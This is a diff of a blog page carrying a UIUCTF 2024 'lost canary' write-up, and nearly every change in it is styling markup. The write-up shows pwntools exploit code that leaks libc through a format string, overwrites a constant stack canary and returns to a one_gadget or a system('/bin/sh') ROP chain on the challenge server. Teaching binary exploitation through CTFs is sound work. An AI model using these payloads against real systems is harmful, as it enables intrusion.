@@ -12,9 +12,6 @@
 <link rel="canonical" href="/posts/uiuctf2024-lost-canary/" />
 
 
-  
-
-
 
 
 <link rel="stylesheet" href="/assets/style.css">
@@ -151,7 +148,7 @@
 <p>After importing the binary into Ghidra, we first noticed that the binary even has symbols. This is quite uncommon, as most reversing challenges come with stripped binaries, since function names often reflect what a function does and would therefore spoil the entire challenge. Aside from some default functions added by the compiler, there are three interesting functions: <code>main</code>, <code>select_station</code> and 32768 similar numbered functions of the format <code>station_xxx</code>.</p>
 <h2 id="main">main<a href="#main" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>So let&rsquo;s start with <code>main</code>.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C" data-lang="C"><span style="display:flex;"><span>undefined8 <span style="color:#a6e22e">main</span>(<span style="color:#66d9ef">void</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-C" data-lang="C"><span style="display:flex;"><span>undefined8 <span style="color:#a6e22e">main</span>(<span style="color:#66d9ef">void</span>)
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>  <span style="color:#a6e22e">setvbuf</span>(stdout,(<span style="color:#66d9ef">char</span> <span style="color:#f92672">*</span>)<span style="color:#ae81ff">0x0</span>,<span style="color:#ae81ff">2</span>,<span style="color:#ae81ff">0</span>);
@@ -164,7 +161,7 @@
 <p>The remaining part of main just prints a welcome text and calls <code>select_station</code>.</p>
 <h2 id="select_station">select_station<a href="#select_station" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>So let&rsquo;s move on to <code>select_station</code>. After some renaming of variables and changing the type of <code>index</code> from <code>uint</code> to <code>int</code> to get a more natural <code>-1</code> instead of the <code>0xffffffff</code> originally decompiled by Ghidra, we end up with the following code:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C" data-lang="C"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">select_station</span>(<span style="color:#66d9ef">void</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-C" data-lang="C"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">select_station</span>(<span style="color:#66d9ef">void</span>)
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>  undefined8 buffer;
@@ -199,7 +196,7 @@
 <p>With this knowledge, we can move on to the station functions.</p>
 <h2 id="station_0">station_0<a href="#station_0" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>Let&rsquo;s start with <code>station_0</code>. After some renaming, we get the following code:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C" data-lang="C"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">station_0</span>(<span style="color:#66d9ef">void</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-C" data-lang="C"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">station_0</span>(<span style="color:#66d9ef">void</span>)
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">char</span> input_buffer [<span style="color:#ae81ff">4100</span>];
@@ -222,7 +219,7 @@
 <p>Lastly, the function checks the canary and fails if the canary was altered. The <code>xor</code> with the following comparison to zero is just a slightly obfuscated comparison, since <code>xor</code> with the same value will flip all <code>1</code> bits to <code>0</code> and leave all <code>0</code> bits unchanged, resulting in all bits being <code>0</code>.</p>
 <h2 id="station_2">station_2<a href="#station_2" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>Since <code>station_1</code> is identical except that it uses a different canary, let&rsquo;s have a look at <code>station_2</code> (again after some renaming):</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C" data-lang="C"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">station_2</span>(<span style="color:#66d9ef">void</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-C" data-lang="C"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">station_2</span>(<span style="color:#66d9ef">void</span>)
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">char</span> buffer [<span style="color:#ae81ff">4</span>];
@@ -243,7 +240,7 @@
 <p>In contrast to both previous functions, the entered ticket is directly read into a short stack buffer. Furthermore and more importantly the stack buffer overflow is accomplished by calling <code>gets</code>, a function that reads an unlimited amount of characters from <code>stdin</code> into the provided buffer. As a result, there is not really a safe way of using <code>gets</code> and the corresponding man page recommends the usage of <code>fgets</code> as a replacement.</p>
 <h2 id="station_7">station_7<a href="#station_7" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p><code>station_7</code> is the next different function:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C" data-lang="C"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">station_7</span>(<span style="color:#66d9ef">void</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-C" data-lang="C"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">station_7</span>(<span style="color:#66d9ef">void</span>)
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">char</span> buffer [<span style="color:#ae81ff">4</span>];
@@ -274,7 +271,7 @@
 <li>constant canaries in the <code>station_xxx</code> functions.</li>
 </ul>
 <p>So let&rsquo;s start by a look on the application&rsquo;s security measures:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ pwn checksec lost_canary
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ pwn checksec lost_canary
 </span></span><span style="display:flex;"><span><span style="color:#f92672">[</span>*<span style="color:#f92672">]</span> <span style="color:#e6db74">&#39;/tmp/lost_canary&#39;</span>
 </span></span><span style="display:flex;"><span>    Arch:     amd64-64-little
 </span></span><span style="display:flex;"><span>    RELRO:    Full RELRO
@@ -321,9 +318,9 @@
 13:0098│+070 0x7fffffffe200 ◂— 0xb802e69ebbdb6672
 </code></pre><p>There we can see our input starting right after the return address at index one. We can furthermore spot the return address into <code>main</code> and further down at index 8 the return address from <code>main</code> back into libc. So let&rsquo;s use that address for finding the base address of libc. After accounting for the arguments from the registers, the wanted libc leak is at argument 13. When we now continue execution, we will see the expected output from our carefully crafted verifier from earlier. If we wouldn&rsquo;t had that knowledge, we would have to experiment a bit until finding the correct index for a stack argument.</p>
 <p>With that knowledge, we can start our exploit script. We can generate some base exploit template with</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ pwn template --host lost-canary.chal.uiuc.tf --port <span style="color:#ae81ff">1337</span> --libc libc-2.31.so lost_canary &gt; lost_canary.py
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ pwn template --host lost-canary.chal.uiuc.tf --port <span style="color:#ae81ff">1337</span> --libc libc-2.31.so lost_canary &gt; lost_canary.py
 </span></span></code></pre></div><p>This template contains mostly boiler plate code that allows us to easily switch between local and remote and to run our exploit with GDB attached. The relevant part is the one at the end between <code>io.start()</code> and <code>io.interactive()</code>. There we can interact with our instance. So let&rsquo;s start by leaking the libc address. For further development, I specify the station in a variable.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>station <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>station <span style="color:#f92672">=</span> <span style="color:#ae81ff">0</span>
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>io<span style="color:#f92672">.</span>start()
 </span></span><span style="display:flex;"><span>
@@ -344,7 +341,7 @@
 </span></span><span style="display:flex;"><span>io<span style="color:#f92672">.</span>interactive()
 </span></span></code></pre></div><p>Since the return address from <code>main</code> into libc is quite commonly used, pwntools is so kind to explicitly feature it as <code>.libc_start_main_return</code>. The subtraction works, since pwntools by default assumes the binary is loaded with a base address of <code>0</code>, so that the subtraction just removes the offset of the instruction returned to, resulting in the base address of the library.</p>
 <p>Let&rsquo;s test the leak. The boiler plate code also features a variable named <code>gdbscript</code>. This variable contains commands that are executed if we start the exploit with GDB. Since we want to verify the leak, let&rsquo;s replace the temporary break point at <code>main</code> with our break at `printf:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># Specify your GDB script here for debugging</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># Specify your GDB script here for debugging</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># GDB will be launched if the exploit is run via e.g.</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># ./exploit.py GDB</span>
 </span></span><span style="display:flex;"><span>gdbscript <span style="color:#f92672">=</span> <span style="color:#e6db74">&#39;&#39;&#39;
@@ -352,9 +349,9 @@
 </span></span></span><span style="display:flex;"><span><span style="color:#e6db74">continue
 </span></span></span><span style="display:flex;"><span><span style="color:#e6db74">&#39;&#39;&#39;</span><span style="color:#f92672">.</span>format(<span style="color:#f92672">**</span>locals())
 </span></span></code></pre></div><p>Furthermore, we want to add the following line to the script, to split our tmux session horizontally with GDB on the right and our exploit on the left (the default is a vertical split with the exploit on the top and GDB on the bottom half)</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>context<span style="color:#f92672">.</span>terminal <span style="color:#f92672">=</span> [<span style="color:#e6db74">&#34;tmux&#34;</span>, <span style="color:#e6db74">&#34;splitw&#34;</span>, <span style="color:#e6db74">&#34;-h&#34;</span>]
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>context<span style="color:#f92672">.</span>terminal <span style="color:#f92672">=</span> [<span style="color:#e6db74">&#34;tmux&#34;</span>, <span style="color:#e6db74">&#34;splitw&#34;</span>, <span style="color:#e6db74">&#34;-h&#34;</span>]
 </span></span></code></pre></div><p>Alternatively, we can make the setting permanently in one of the possible config files, for example in <code>~/.config/pwn.conf</code>:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-ini" data-lang="ini"><span style="display:flex;"><span><span style="color:#66d9ef">[context]</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-ini" data-lang="ini"><span style="display:flex;"><span><span style="color:#66d9ef">[context]</span>
 </span></span><span style="display:flex;"><span><span style="color:#a6e22e">terminal</span><span style="color:#f92672">=</span><span style="color:#e6db74">[&#34;tmux&#34;, &#34;splitw&#34;, &#34;-h&#34;]</span>
 </span></span></code></pre></div><p>If we now start the script locally with GDB, we can compare the location of the libc with the leaked one from our script. To do that, we first start the script in tmux with <code>python lost_canary.py GDB LOCAL</code>. Now the script will interact with the challenge and break at <code>printf</code>. Like previously, we have to continue at the first <code>printf</code>. Since we also want to see the output of <code>printf</code> to get a proper leak, we <code>finish</code> the call to <code>printf</code>. Now we have the libc leak logged in our script and can compare it with the real one. To get the libc base address, we can use the command <code>vmmap</code> in GDB, which will list us all memory regions, including those for libc. The first entry of libc should be equal with our logged address.</p>
 <pre tabindex="0"><code class="language-gdb" data-lang="gdb">pwndbg&gt; vmmap
@@ -394,7 +391,7 @@ LEGEND: STACK | HEAP | CODE | DATA | RWX | RODATA
 <p>In order to pass the canary, we have to overwrite it with the same value. Since the canaries are constant values from the application, we know the value. The problem is, most of the canaries contain at least one character that will trigger the stop of one of the input functions. As a result, we have to find a function with a canary that does not have a stopper.</p>
 <p>Our first naive approach was to just execute the function with pwntools <code>process</code>, overwrite the return address with an invalid value and search for an instance that crashes. This would work, since if the canary would contain a stopper character, the additional input characters would be ignored and the application would just exit normally. Unfortunately, this does not work, since we were unable to get the return code of the process. The next best alternative would be to execute the process in a shell chained with an echo to register a successful termination (<code>lost_canary &amp;&amp; echo FINE</code>). After some testing, we ditched this approach, because it was quite slow.</p>
 <p>As an alternative, we decided to disassemble the station functions, match the disassembly with the relevant functions that may stop our overwrite attempt and check their constraints with the corresponding canary.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># for a nice progress bar</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># for a nice progress bar</span>
 </span></span><span style="display:flex;"><span><span style="color:#f92672">import</span> tqdm
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># find a suitable station for overwriting the complete canary</span>
@@ -436,7 +433,7 @@ LEGEND: STACK | HEAP | CODE | DATA | RWX | RODATA
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>station <span style="color:#f92672">=</span> get_station()
 </span></span></code></pre></div><p>When a library function is called, the code calls a little snippet that gets the address of that function from the GOT and calls the function. The collection of these snippets is called Procedure Linkage Table (PLT).</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-asm" data-lang="asm"><span style="display:flex;"><span>                        <span style="color:#960050;background-color:#1e0010">**************************************************************</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-asm" data-lang="asm"><span style="display:flex;"><span>                        <span style="color:#960050;background-color:#1e0010">**************************************************************</span>
 </span></span><span style="display:flex;"><span>                        <span style="color:#960050;background-color:#1e0010">*</span>                       <span style="color:#a6e22e">THUNK</span> <span style="color:#66d9ef">FUNCTION</span>                       *
 </span></span><span style="display:flex;"><span>                        <span style="color:#960050;background-color:#1e0010">**************************************************************</span>
 </span></span><span style="display:flex;"><span>                        <span style="color:#a6e22e">thunk</span> <span style="color:#66d9ef">char</span> * <span style="color:#66d9ef">gets</span>(<span style="color:#66d9ef">char</span> * <span style="color:#66d9ef">__s</span>)
@@ -474,7 +471,7 @@ LEGEND: STACK | HEAP | CODE | DATA | RWX | RODATA
 </span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">0010118</span><span style="color:#a6e22e">f</span> <span style="color:#ae81ff">00</span>              <span style="color:#960050;background-color:#1e0010">??</span>         <span style="color:#ae81ff">00</span><span style="color:#66d9ef">h</span>
 </span></span></code></pre></div><p>As previously, pwntools offers us simple functions to get the address and the size of functions, an easy to use disassembler and a function to read the canaries. Please be aware, that pwntools will create a folder in <code>/tmp</code> to execute the disassembling of a function. Since we call the disassembler quite often, this will spam your <code>/tmp</code> until the script may clean it up during exit.</p>
 <p>After some time (about half an hour on my 12 year old laptop), we get the result: The canary of <code>station_14927</code> does not contain a character that will stop the input function.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-C" data-lang="C"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">station_14927</span>(<span style="color:#66d9ef">void</span>)
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-C" data-lang="C"><span style="display:flex;"><span><span style="color:#66d9ef">void</span> <span style="color:#a6e22e">station_14927</span>(<span style="color:#66d9ef">void</span>)
 </span></span><span style="display:flex;"><span>
 </span></span><span style="display:flex;"><span>{
 </span></span><span style="display:flex;"><span>  <span style="color:#66d9ef">char</span> local_14 [<span style="color:#ae81ff">4</span>];
@@ -500,9 +497,9 @@ LEGEND: STACK | HEAP | CODE | DATA | RWX | RODATA
 </ol>
 <h3 id="one-gadget">one gadget<a href="#one-gadget" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h3>
 <p>Before we start the process of finding a suitable one gadget, let&rsquo;s first ensure, that we execute the binary with the correct libc, as different versions of libc populate registers with different values in lots of functions. If we use our generated exploit script, pwntools will handle that for us. Otherwise, we can use <code>patchtelf</code> to set the interpreter and library path such that the application loads the provided loader and libc. We have to also set the loader, since it is coupled with the libc and having a version mismatch will likely cause a crash on startup.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ patchelf --set-interpreter /tmp/ld-2.31.so --add-rpath . --output lost_canary_local lost_canary
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ patchelf --set-interpreter /tmp/ld-2.31.so --add-rpath . --output lost_canary_local lost_canary
 </span></span></code></pre></div><p>As the binary will search for a <code>libc.so.6</code> in the library path, we also have to rename the provided libc or create a symlink:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ ln -s libc-2.31.so libc.so.6
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ ln -s libc-2.31.so libc.so.6
 </span></span></code></pre></div><p>Since one gadgets must fullfill certain conditions, lets break at the start of <code>station_14927</code> and step with <code>ni</code> (for next instruction) until we reach the return. Or we can again use <code>finish</code>, but this also executes the return. As a quality of live feature, GDB automatically executes the last command, if we just hit enter. With the <code>context</code> command, which is automatically executed every time we break, i.e. after each <code>ni</code>, we can get a good overview of the current state.</p>
 <pre tabindex="0"><code class="language-gdb" data-lang="gdb">pwndbg&gt; finish
 Run till exit from #0  0x00005555556e01fe in station_14927 ()
@@ -560,7 +557,7 @@ LEGEND: STACK | HEAP | CODE | DATA | RWX | RODATA
    3   0x5555555551ee _start+46
 ───────────────────────────────────────────────────────────────────────────────────────────────────────────────────
 </code></pre><p>Now we only need a list of one gadgets to find a suitable:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ one_gadget libc-2.31.so
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-shell" data-lang="shell"><span style="display:flex;"><span>$ one_gadget libc-2.31.so
 </span></span><span style="display:flex;"><span>0xe3afe execve<span style="color:#f92672">(</span><span style="color:#e6db74">&#34;/bin/sh&#34;</span>, r15, r12<span style="color:#f92672">)</span>
 </span></span><span style="display:flex;"><span>constraints:
 </span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>r15<span style="color:#f92672">]</span> <span style="color:#f92672">==</span> NULL <span style="color:#f92672">||</span> r15 <span style="color:#f92672">==</span> NULL <span style="color:#f92672">||</span> r15 is a valid argv
@@ -577,7 +574,7 @@ LEGEND: STACK | HEAP | CODE | DATA | RWX | RODATA
 </span></span><span style="display:flex;"><span>  <span style="color:#f92672">[</span>rdx<span style="color:#f92672">]</span> <span style="color:#f92672">==</span> NULL <span style="color:#f92672">||</span> rdx <span style="color:#f92672">==</span> NULL <span style="color:#f92672">||</span> rdx is a valid envp
 </span></span></code></pre></div><p>If this list does not feature enough one gadgets, we can get a longer list by increasing the level (e.g. <code>-l 10</code>). In this case, we already have a match: The second entry in the list fullfills our conditions.</p>
 <p>So lets build the remaining part of the exploit:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>rop_chain <span style="color:#f92672">=</span> p64(libc<span style="color:#f92672">.</span>address <span style="color:#f92672">+</span> <span style="color:#ae81ff">0xe3b01</span>) <span style="color:#75715e"># one_gadget with rdx &amp; r15 == NULL</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span>rop_chain <span style="color:#f92672">=</span> p64(libc<span style="color:#f92672">.</span>address <span style="color:#f92672">+</span> <span style="color:#ae81ff">0xe3b01</span>) <span style="color:#75715e"># one_gadget with rdx &amp; r15 == NULL</span>
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># buffer + canary + base pointer + return address</span>
 </span></span><span style="display:flex;"><span>payload <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;A&#34;</span><span style="color:#f92672">*</span><span style="color:#ae81ff">4</span> <span style="color:#f92672">+</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;eY iEuas&#34;</span> <span style="color:#f92672">+</span> p64(<span style="color:#ae81ff">0</span>) <span style="color:#f92672">+</span> rop_chain
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># overflow buffer</span>
@@ -586,7 +583,7 @@ LEGEND: STACK | HEAP | CODE | DATA | RWX | RODATA
 </span></span><span style="display:flex;"><span>io<span style="color:#f92672">.</span>interactive()
 </span></span></code></pre></div><h2 id="rop-chain">ROP chain<a href="#rop-chain" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>With our ROP chain, we want to call <code>system(&quot;/bin/sh&quot;)</code>. As a result, we need to set <code>rdi</code>, the register for the first argument, to a pointer to <code>/bin/sh</code> and call <code>system</code>. Getting the string <code>/bin/sh</code> is no problem, since libc needs it interally for <code>system</code>. Furthermore the address of system can easily optained by pwntools. Pwntools also provides <code>p64</code>, a function to pack an integer into 8 bytes in the endianess needed by our application. The only common problem with ROP chains are instructions operating on <code>xmm</code> registers. Those registers are 128 bit wide and their instructions require the stack to be aligned to 16 byte. As a consequence of lots of functions, including <code>system</code> using them, we have to align the stack correctly. This can be achieved by a <code>ret</code> gadget, as it simply pops a return address from the stack and doesn&rsquo;t change something else, i.e. a <code>ret</code> gadget is some sort of <code>nop</code> for ROP. The rest of the procedure is identical to the one gadget case.</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># find a set of rop gadgets</span>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#75715e"># find a set of rop gadgets</span>
 </span></span><span style="display:flex;"><span>rop <span style="color:#f92672">=</span> ROP(libc)
 </span></span><span style="display:flex;"><span><span style="color:#75715e"># build rop chain</span>
 </span></span><span style="display:flex;"><span>rop_chain <span style="color:#f92672">=</span> <span style="color:#e6db74">b</span><span style="color:#e6db74">&#34;&#34;</span>
@@ -612,24 +609,24 @@ LEGEND: STACK | HEAP | CODE | DATA | RWX | RODATA
 </span></span></code></pre></div><h2 id="flag">Flag<a href="#flag" class="hanchor" ariaLabel="Anchor">&#8983;</a> </h2>
 <p>If we now run the exploit, we get a shell.</p>
 <p>By examining the Dockerfile, we can locate the flag at <code>/flag.txt</code>:</p>
-<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;"><code class="language-Dockerfile" data-lang="Dockerfile"><span style="display:flex;"><span><span style="color:#66d9ef">FROM</span><span style="color:#e6db74"> ubuntu:20.04 as chroot</span><span style="color:#960050;background-color:#1e0010">
-</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010"></span><span style="color:#66d9ef">FROM</span><span style="color:#e6db74"> gcr.io/kctf-docker/challenge@sha256:eb0f8c3b97460335f9820732a42702c2fa368f7d121a671c618b45bbeeadab28</span><span style="color:#960050;background-color:#1e0010">
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-Dockerfile" data-lang="Dockerfile"><span style="display:flex;"><span><span style="color:#66d9ef">FROM</span> <span style="color:#e6db74">ubuntu:20.04</span> <span style="color:#66d9ef">as</span> <span style="color:#e6db74">chroot</span><span style="color:#960050;background-color:#1e0010">
+</span></span></span><span style="display:flex;"><span><span style="color:#66d9ef">FROM</span> <span style="color:#e6db74">gcr.io/kctf-docker/challenge@sha256:eb0f8c3b97460335f9820732a42702c2fa368f7d121a671c618b45bbeeadab28</span><span style="color:#960050;background-color:#1e0010">
 </span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">
-</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010"></span><span style="color:#66d9ef">COPY</span> --from<span style="color:#f92672">=</span>chroot / /chroot<span style="color:#960050;background-color:#1e0010">
-</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010"></span><span style="color:#66d9ef">RUN</span> mkdir -p /chroot/home/user<span style="color:#960050;background-color:#1e0010">
-</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010"></span><span style="color:#66d9ef">COPY</span> ./lost_canary /chroot/home/user<span style="color:#960050;background-color:#1e0010">
-</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010"></span><span style="color:#66d9ef">COPY</span> ./flag.txt /chroot/<span style="color:#960050;background-color:#1e0010">
+</span></span></span><span style="display:flex;"><span><span style="color:#66d9ef">COPY</span> --from<span style="color:#f92672">=</span>chroot / /chroot<span style="color:#960050;background-color:#1e0010">
+</span></span></span><span style="display:flex;"><span><span style="color:#66d9ef">RUN</span> mkdir -p /chroot/home/user<span style="color:#960050;background-color:#1e0010">
+</span></span></span><span style="display:flex;"><span><span style="color:#66d9ef">COPY</span> ./lost_canary /chroot/home/user<span style="color:#960050;background-color:#1e0010">
+</span></span></span><span style="display:flex;"><span><span style="color:#66d9ef">COPY</span> ./flag.txt /chroot/<span style="color:#960050;background-color:#1e0010">
 </span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">
-</span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010"></span><span style="color:#66d9ef">COPY</span> nsjail.cfg /home/user/<span style="color:#960050;background-color:#1e0010">
+</span></span></span><span style="display:flex;"><span><span style="color:#66d9ef">COPY</span> nsjail.cfg /home/user/<span style="color:#960050;background-color:#1e0010">
 </span></span></span><span style="display:flex;"><span><span style="color:#960050;background-color:#1e0010">
